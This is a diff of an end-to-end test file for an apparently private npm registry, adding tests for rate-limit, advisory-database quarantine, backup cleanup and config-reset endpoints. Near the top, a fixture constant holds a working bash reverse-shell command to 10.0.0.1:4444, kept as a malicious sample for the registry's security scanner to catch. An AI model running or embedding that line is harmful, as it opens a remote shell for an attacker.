@@ -1,8 +1,13 @@
+import fs from 'node:fs';
+import path from 'node:path';
 import request from 'supertest';
 import { ADMIN, DEVELOPER, createTestApp, type TestContext } from './app-factory';
 import { makeNpmTarball } from './fixtures';
 import { getConfig, getEnvConfig } from '../src/config/config';
 import { clearDictionaryOverrides, refreshDictionaryOverrides } from '../src/config/overrides';
+import { BackupService } from '../src/maintenance/backup.service';
+
+const sleep = (ms: number) => new Promise((resolve) => setTimeout(resolve, ms));
 
 /** 与 security.e2e-spec 同款恶意样本：扫描开启时命中 critical 被拦截 */
 const REVERSE_SHELL = `const { exec } = require('child_process');\nexec('bash -i >& /dev/tcp/10.0.0.1/4444 0>&1');\n`;
@@ -60,7 +65,7 @@ describe('字典管理（e2e）', () => {
     expect(groups[0].items).toHaveLength(6);
     expect(groups[1].items).toHaveLength(3);
     expect(groups[2].items).toHaveLength(2);
-    expect(groups[3].items).toHaveLength(2);
+    expect(groups[3].items).toHaveLength(3);
     expect(groups[4].items).toHaveLength(1);
     expect(groups[5].items).toHaveLength(2);
 
@@ -272,5 +277,173 @@ describe('字典管理（e2e）', () => {
     await saveDict(ctx, { 'security.scanEnabled': true }).expect(200);
     refreshDictionaryOverrides();
     expect(getConfig().security.scanEnabled).toBe(true);
+  });
+
+  it('writeMax 字典覆盖即时生效：同窗口第 3 次写请求 429', async () => {
+    await saveDict(ctx, {
+      'rateLimit.enabled': true,
+      'rateLimit.windowMs': 1000,
+      'rateLimit.authMax': 1000,
+      'rateLimit.writeMax': 2,
+      'rateLimit.readMax': 1000,
+    }).expect(200);
+
+    // 等旧窗口过期，从本用例起按 writeMax=2 计数
+    await sleep(1200);
+    await saveDict(ctx, { 'security.requireSignature': false }).expect(200);
+    await saveDict(ctx, { 'security.requireSignature': false }).expect(200);
+    const blocked = await saveDict(ctx, { 'security.requireSignature': false }).expect(429);
+    expect(blocked.body.code).toBe('SYS_RATE_LIMITED');
+    expect(blocked.headers['ratelimit-limit']).toBe('2');
+
+    // 关掉总开关并等窗口过期的双保险，避免 429 尾巴影响后续用例
+    await sleep(1200);
+    await saveDict(ctx, { 'rateLimit.enabled': false }).expect(200);
+  });
+
+  it('readMax 字典覆盖即时生效：控制台读第 3 次 429，registry 独立桶不受影响', async () => {
+    await saveDict(ctx, {
+      'rateLimit.enabled': true,
+      'rateLimit.windowMs': 1000,
+      'rateLimit.writeMax': 1000,
+      'rateLimit.readMax': 2,
+    }).expect(200);
+
+    await sleep(1200);
+    await request(ctx.baseUrl).get('/api/v1/packages').auth(ADMIN.username, ADMIN.password).expect(200);
+    await request(ctx.baseUrl).get('/api/v1/packages').auth(ADMIN.username, ADMIN.password).expect(200);
+    const blocked = await request(ctx.baseUrl)
+      .get('/api/v1/packages')
+      .auth(ADMIN.username, ADMIN.password)
+      .expect(429);
+    expect(blocked.body.code).toBe('SYS_RATE_LIMITED');
+    expect(blocked.headers['ratelimit-limit']).toBe('2');
+
+    // npm 协议 GET 计入独立 registry 桶（registryMax 基线 20000），readMax 打满也照常放行
+    await request(ctx.baseUrl).get('/npm/e2e-dict-crossproc').expect(200);
+
+    await sleep(1200);
+    await saveDict(ctx, { 'rateLimit.enabled': false }).expect(200);
+  });
+
+  it('requireAdvisoryDb 字典覆盖：空漏洞库判定由 medium 放行变为 high 隔离', async () => {
+    const makeClean = (name: string) => makeNpmTarball(name, '1.0.0', {}, { 'index.js': 'module.exports = 1;' });
+
+    // env 基线 false：漏洞库为空仍按 medium(WARN) 放行
+    await publish(ctx, 'e2e-dict-advisory-off', '1.0.0', await makeClean('e2e-dict-advisory-off')).expect(201);
+
+    await saveDict(ctx, { 'security.requireAdvisoryDb': true }).expect(200);
+    expect(getConfig().security.requireAdvisoryDb).toBe(true);
+    expect(getEnvConfig().security.requireAdvisoryDb).toBe(false);
+
+    // high ≥ quarantineSeverity(high) → 进隔离区，发布被 409 SEC_QUARANTINED 拒绝
+    const quarantined = await publish(ctx, 'e2e-dict-advisory-on', '1.0.0', await makeClean('e2e-dict-advisory-on')).expect(409);
+    expect(quarantined.body.error).toBe('SEC_QUARANTINED');
+
+    // 恢复默认（新 DELETE 单项接口）后同类包重新放行
+    await request(ctx.baseUrl)
+      .del('/api/v1/dictionary/security.requireAdvisoryDb')
+      .auth(ADMIN.username, ADMIN.password)
+      .expect(200);
+    await publish(ctx, 'e2e-dict-advisory-reset', '1.0.0', await makeClean('e2e-dict-advisory-reset')).expect(201);
+  });
+
+  it('backup.gcDays 字典覆盖：宽限回收按字典值执行，恢复默认后回到只增不删', async () => {
+    // env 基线 0 = 只增不删
+    expect(getEnvConfig().backup.gcDays).toBe(0);
+
+    await saveDict(ctx, { 'backup.gcDays': 7 }).expect(200);
+    expect(getConfig().backup.gcDays).toBe(7);
+    const list = await request(ctx.baseUrl).get('/api/v1/dictionary').auth(ADMIN.username, ADMIN.password).expect(200);
+    expect(itemOf(list, 'backup.gcDays').overridden).toBe(true);
+
+    const backup = ctx.app.get(BackupService);
+    const dir = getConfig().backup.dir;
+    const bucket = path.join(dir, 'ab');
+    fs.mkdirSync(bucket, { recursive: true });
+    const stale = path.join(bucket, 'a'.repeat(64)); // 未引用 + 超宽限期 → 应回收
+    const fresh = path.join(bucket, 'b'.repeat(64)); // 未引用但刚落盘 → 保守保留
+    fs.writeFileSync(stale, 'x');
+    fs.writeFileSync(fresh, 'y');
+    const old30d = new Date(Date.now() - 30 * 86_400_000);
+    fs.utimesSync(stale, old30d, old30d);
+
+    const swept = await backup.runSweep();
+    expect(swept.gcRemoved).toBeGreaterThanOrEqual(1);
+    expect(fs.existsSync(stale)).toBe(false);
+    expect(fs.existsSync(fresh)).toBe(true);
+
+    // 行内「恢复默认」删除覆盖 → 回到 env 基线 0，回收整体停用
+    await request(ctx.baseUrl)
+      .del('/api/v1/dictionary/backup.gcDays')
+      .auth(ADMIN.username, ADMIN.password)
+      .expect(200);
+    expect(getConfig().backup.gcDays).toBe(0);
+    const stale2 = path.join(bucket, 'c'.repeat(64));
+    fs.writeFileSync(stale2, 'x');
+    fs.utimesSync(stale2, old30d, old30d);
+
+    const afterReset = await backup.runSweep();
+    expect(afterReset.gcRemoved).toBe(0);
+    expect(fs.existsSync(stale2)).toBe(true);
+    fs.rmSync(stale2, { force: true });
+    fs.rmSync(fresh, { force: true });
+  });
+
+  it('恢复默认：权限、未登记拒绝、单项与全量、幂等、审计', async () => {
+    const anon = await request(ctx.baseUrl).del('/api/v1/dictionary/rateLimit.authMax').expect(401);
+    expect(anon.body.code).toBe('AUTH_UNAUTHENTICATED');
+
+    const dev = await request(ctx.baseUrl)
+      .del('/api/v1/dictionary/rateLimit.authMax')
+      .auth(DEVELOPER.username, DEVELOPER.password)
+      .expect(403);
+    expect(dev.body.code).toBe('AUTH_FORBIDDEN');
+
+    const unknown = await request(ctx.baseUrl)
+      .del('/api/v1/dictionary/not.exists')
+      .auth(ADMIN.username, ADMIN.password)
+      .expect(400);
+    expect(unknown.body.code).toBe('SYS_VALIDATION');
+
+    // 保存两项 → 删单项：只有该项回 env 基线，另一项保持覆盖
+    await saveDict(ctx, { 'retention.logDays': 30, 'backup.intervalMinutes': 120 }).expect(200);
+    const resetOne = await request(ctx.baseUrl)
+      .del('/api/v1/dictionary/retention.logDays')
+      .auth(ADMIN.username, ADMIN.password)
+      .expect(200);
+    expect(itemOf(resetOne, 'retention.logDays')).toMatchObject({
+      value: getEnvConfig().retention.logDays,
+      overridden: false,
+    });
+    expect(itemOf(resetOne, 'backup.intervalMinutes')).toMatchObject({ value: 120, overridden: true });
+    expect(getConfig().retention.logDays).toBe(getEnvConfig().retention.logDays);
+
+    // 幂等：覆盖行已不存在时重复删除仍成功
+    const again = await request(ctx.baseUrl)
+      .del('/api/v1/dictionary/retention.logDays')
+      .auth(ADMIN.username, ADMIN.password)
+      .expect(200);
+    expect((again.body.data.resetKeys as string[]).length).toBeLessThanOrEqual(1);
+
+    // 全量恢复：不再有任何覆盖行，getConfig 全部回到 env 基线
+    const all = await request(ctx.baseUrl)
+      .del('/api/v1/dictionary')
+      .auth(ADMIN.username, ADMIN.password)
+      .expect(200);
+    const items = (all.body.data.groups as { items: Record<string, unknown>[] }[]).flatMap((group) => group.items);
+    expect(items).toHaveLength(17);
+    expect(items.every((item) => item.overridden === false)).toBe(true);
+    expect(getConfig().backup.intervalMinutes).toBe(getEnvConfig().backup.intervalMinutes);
+    expect(getConfig().rateLimit.enabled).toBe(false);
+
+    // 审计：config.dictionary.reset 已落账
+    const audit = await request(ctx.baseUrl)
+      .get('/api/v1/audit-logs?action=config.dictionary.reset')
+      .auth(ADMIN.username, ADMIN.password)
+      .expect(200);
+    const rows = audit.body.data.items as Array<Record<string, unknown>>;
+    expect(rows.length).toBeGreaterThanOrEqual(1);
+    expect(rows[0].resource_type).toBe('sys_dictionary');
   });
 });
